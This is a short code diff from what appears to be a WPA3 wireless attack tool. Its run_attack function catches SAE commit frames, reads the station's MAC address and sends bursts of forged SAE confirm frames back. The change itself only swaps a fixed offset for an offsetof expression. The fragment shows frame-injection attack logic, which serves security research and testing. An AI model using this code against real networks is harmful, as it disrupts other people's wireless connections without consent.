@@ -25,7 +25,7 @@ void run_attack(RunStatus &rs) {
 		[&](const frame_raw_t &frame, int fd, const sockaddr_ll &addr) -> optional<bool> {
 			if(!sae_helper::parse_sae_commit(frame)) return nullopt;
 			const uint16_t rt_len = radiotap::get_rt_len(frame);
-			const HWAddress<6> sta_mac(frame.data() + rt_len + dot11::ADDR2_OFFSET);
+			const HWAddress<6> sta_mac(frame.data() + rt_len + offsetof(dot11::MgmtHdr, addr2));
 			const auto bytes = sae_helper::make_sae_confirm(ap_mac, sta_mac).serialize();
 			for(int i = 0; i < burst_size; ++i)
 				sendto(fd, bytes.data(), bytes.size(), MSG_DONTWAIT,
